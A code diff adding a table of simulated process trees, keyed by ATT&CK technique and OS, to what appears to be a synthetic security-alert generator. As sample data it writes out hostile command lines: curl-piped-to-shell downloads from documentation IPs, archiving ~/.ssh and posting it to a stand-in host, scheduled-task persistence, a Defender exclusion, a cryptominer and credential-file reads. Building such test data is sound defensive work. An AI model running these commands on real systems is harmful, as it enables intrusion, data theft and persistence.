@@ -141,6 +141,166 @@ ENDPOINT_CHAINS: dict[str, dict[str, list[tuple[str, str, str, str | None]]]] = 
     },
 }
 
+# Process trees around the ENDPOINT_CHAINS process, per technique and OS:
+# (alerting index, nodes). A node is (parent index, process, command line,
+# user, verdict); the one node with parent None is the root. The alerting
+# node is the ENDPOINT_CHAINS entry (same process, command line and user)
+# under a node named as the chain's parent; a test checks that. A user of
+# None is the alert's user, and "{user}" in a command line is its account
+# name. Verdicts: "malicious", "suspicious" or "normal". Siblings are shown
+# in the order listed here.
+_SYSTEM = "NT AUTHORITY\\SYSTEM"
+PROCESS_TREES: dict[str, dict[str, tuple[int, list[tuple[int | None, str, str, str | None, str]]]]] = {
+    "T1059": {
+        "windows": (2, [
+            (None, "explorer.exe", "C:\\Windows\\Explorer.EXE", None, "normal"),
+            (0, "winword.exe", '"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE" /n '
+                '"C:\\Users\\{user}\\Downloads\\Q4_Invoice.docm"', None, "suspicious"),
+            (1, "powershell.exe", ENDPOINT_CHAINS["T1059"]["windows"][0][2], None, "malicious"),
+            (2, "cmd.exe", "cmd.exe /c whoami /all", None, "suspicious"),
+            (2, "net.exe", "net.exe user /domain", None, "suspicious"),
+            (2, "conhost.exe", "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1", None, "normal"),
+        ]),
+        "linux": (2, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "sshd", "/usr/sbin/sshd -D", "root", "normal"),
+            (1, "bash", 'bash -c "curl -s http://203.0.113.47/i.sh | sh"', None, "malicious"),
+            (2, "curl", "curl -s http://203.0.113.47/i.sh", None, "suspicious"),
+            (2, "sh", "sh", None, "malicious"),
+            (4, "crontab", "crontab -l", None, "suspicious"),
+        ]),
+    },
+    "T1204": {
+        "windows": (2, [
+            (None, "userinit.exe", "C:\\Windows\\system32\\userinit.exe", None, "normal"),
+            (0, "explorer.exe", "C:\\Windows\\Explorer.EXE", None, "normal"),
+            (1, "Invoice_2026-12.pdf.exe", '"C:\\Users\\{user}\\Downloads\\Invoice_2026-12.pdf.exe"', None, "malicious"),
+            (2, "cmd.exe", 'cmd.exe /c schtasks /create /tn "OneDrive Sync" /tr C:\\ProgramData\\sync\\upd.exe '
+                "/sc onlogon", None, "malicious"),
+            (3, "schtasks.exe", 'schtasks /create /tn "OneDrive Sync" /tr C:\\ProgramData\\sync\\upd.exe /sc onlogon',
+             None, "malicious"),
+            (2, "rundll32.exe", '"C:\\Windows\\System32\\rundll32.exe" C:\\ProgramData\\sync\\core.dll,Init',
+             None, "malicious"),
+            (1, "OUTLOOK.EXE", '"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE"', None, "normal"),
+        ]),
+        "linux": (3, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "gnome-terminal-server", "/usr/libexec/gnome-terminal-server", None, "normal"),
+            (1, "bash", "bash", None, "normal"),
+            (2, "update.sh", "/bin/sh /home/{user}/Downloads/update.sh --silent", None, "malicious"),
+            (3, "chmod", "chmod +x /tmp/.cache/agent", None, "suspicious"),
+            (3, "agent", "/tmp/.cache/agent --daemon", None, "malicious"),
+        ]),
+    },
+    "T1190": {
+        "windows": (3, [
+            (None, "services.exe", "C:\\Windows\\system32\\services.exe", _SYSTEM, "normal"),
+            (0, "svchost.exe", "C:\\Windows\\system32\\svchost.exe -k iissvcs", _SYSTEM, "normal"),
+            (1, "w3wp.exe", 'c:\\windows\\system32\\inetsrv\\w3wp.exe -ap "shop" -v "v4.0"', "IIS APPPOOL\\shop",
+             "suspicious"),
+            (2, "cmd.exe", 'cmd.exe /c "whoami && net user /domain"', "IIS APPPOOL\\shop", "malicious"),
+            (3, "whoami.exe", "whoami", "IIS APPPOOL\\shop", "suspicious"),
+            (3, "net.exe", "net user /domain", "IIS APPPOOL\\shop", "suspicious"),
+            (5, "net1.exe", "C:\\Windows\\system32\\net1 user /domain", "IIS APPPOOL\\shop", "suspicious"),
+        ]),
+        "linux": (2, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "java", "/usr/bin/java -Xmx1g -jar /opt/shop/shop-api.jar", "www-data", "suspicious"),
+            (1, "sh", 'sh -c "id; uname -a; cat /etc/passwd"', "www-data", "malicious"),
+            (2, "id", "id", "www-data", "suspicious"),
+            (2, "uname", "uname -a", "www-data", "suspicious"),
+            (2, "cat", "cat /etc/passwd", "www-data", "suspicious"),
+        ]),
+    },
+    "T1110": {
+        "windows": (2, [
+            (None, "wininit.exe", "wininit.exe", _SYSTEM, "normal"),
+            (0, "services.exe", "C:\\Windows\\system32\\services.exe", _SYSTEM, "normal"),
+            (1, "svchost.exe", "C:\\Windows\\System32\\svchost.exe -k termsvcs -s TermService",
+             "NT AUTHORITY\\NETWORK SERVICE", "suspicious"),
+            (0, "lsass.exe", "C:\\Windows\\system32\\lsass.exe", _SYSTEM, "normal"),
+        ]),
+        "linux": (2, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "sshd", "/usr/sbin/sshd -D", "root", "normal"),
+            (1, "sshd", "sshd: root [priv]", "root", "suspicious"),
+            (1, "sshd", "sshd: admin [priv]", "root", "suspicious"),
+            (1, "sshd", "sshd: oracle [priv]", "root", "suspicious"),
+        ]),
+    },
+    "T1078": {
+        "windows": (3, [
+            (None, "wininit.exe", "wininit.exe", _SYSTEM, "normal"),
+            (0, "services.exe", "C:\\Windows\\system32\\services.exe", _SYSTEM, "normal"),
+            (1, "svchost.exe", "C:\\Windows\\System32\\svchost.exe -k termsvcs -s TermService",
+             "NT AUTHORITY\\NETWORK SERVICE", "normal"),
+            (2, "rdpclip.exe", '"C:\\Windows\\System32\\rdpclip.exe"', None, "suspicious"),
+            (0, "lsass.exe", "C:\\Windows\\system32\\lsass.exe", _SYSTEM, "normal"),
+        ]),
+        "linux": (4, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "sshd", "/usr/sbin/sshd -D", "root", "normal"),
+            (1, "sshd", "sshd: {user}@pts/0", None, "normal"),
+            (2, "bash", "-bash", None, "normal"),
+            (3, "sudo", "sudo -i", None, "suspicious"),
+            (4, "bash", "-bash", "root", "suspicious"),
+            (5, "cat", "cat /root/.ssh/authorized_keys", "root", "suspicious"),
+        ]),
+    },
+    "T1071": {
+        "windows": (2, [
+            (None, "userinit.exe", "C:\\Windows\\system32\\userinit.exe", None, "normal"),
+            (0, "explorer.exe", "C:\\Windows\\Explorer.EXE", None, "normal"),
+            (1, "rundll32.exe", ENDPOINT_CHAINS["T1071"]["windows"][0][2], None, "malicious"),
+            (2, "cmd.exe", "cmd.exe /c ipconfig /all", None, "suspicious"),
+            (3, "ipconfig.exe", "ipconfig /all", None, "suspicious"),
+            (1, "msedge.exe", '"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe"', None, "normal"),
+        ]),
+        "linux": (4, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "cron", "/usr/sbin/cron -f", "root", "normal"),
+            (1, "sh", "/bin/sh -c tar czf /tmp/.s /home/{user}/.ssh", None, "malicious"),
+            (2, "tar", "tar czf /tmp/.s /home/{user}/.ssh", None, "malicious"),
+            (1, "curl", "curl -s -X POST https://cdn-sync.example/b --data-binary @/tmp/.s", None, "malicious"),
+            (1, "run-parts", "run-parts /etc/cron.hourly", "root", "normal"),
+        ]),
+    },
+    "T1496": {
+        "windows": (3, [
+            (None, "services.exe", "C:\\Windows\\system32\\services.exe", _SYSTEM, "normal"),
+            (0, "svchost.exe", "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Schedule", _SYSTEM, "normal"),
+            (1, "cmd.exe", "cmd.exe /c start /b C:\\ProgramData\\perf\\svchosts.exe", None, "suspicious"),
+            (2, "svchosts.exe", ENDPOINT_CHAINS["T1496"]["windows"][0][2], None, "malicious"),
+            (2, "powershell.exe", "powershell.exe -NoP Add-MpPreference -ExclusionPath C:\\ProgramData\\perf",
+             None, "malicious"),
+        ]),
+        "linux": (4, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "cron", "/usr/sbin/cron -f", "root", "normal"),
+            (1, "bash", 'bash -c "curl -s http://203.0.113.88/x.sh | bash"', None, "suspicious"),
+            (2, "curl", "curl -s http://203.0.113.88/x.sh", None, "suspicious"),
+            (2, "xmrig", "/tmp/.x/xmrig -o stratum+tcp://203.0.113.88:3333 --donate-level 1 -B", None, "malicious"),
+        ]),
+    },
+    "T1046": {
+        "windows": (2, [
+            (None, "explorer.exe", "C:\\Windows\\Explorer.EXE", None, "normal"),
+            (0, "cmd.exe", '"C:\\Windows\\system32\\cmd.exe"', None, "suspicious"),
+            (1, "nmap.exe", '"C:\\Tools\\nmap\\nmap.exe" -sS -p 1-1024 10.20.0.0/24', None, "suspicious"),
+            (1, "ping.exe", "ping -n 1 10.20.0.1", None, "suspicious"),
+            (1, "arp.exe", "arp -a", None, "suspicious"),
+        ]),
+        "linux": (4, [
+            (None, "systemd", "/sbin/init", "root", "normal"),
+            (0, "sshd", "/usr/sbin/sshd -D", "root", "normal"),
+            (1, "sshd", "sshd: {user}@pts/1", None, "normal"),
+            (2, "bash", "-bash", None, "normal"),
+            (3, "nmap", "nmap -sS -p 22,80,443,3389 10.20.0.0/24", None, "suspicious"),
+            (3, "ip", "ip -4 addr show", None, "suspicious"),
+        ]),
+    },
+}
+
 INCIDENT_TITLES = {
     "SQLi":       "SQL Injection campaign detected",
     "DDoS":       "Distributed Denial of Service attack",
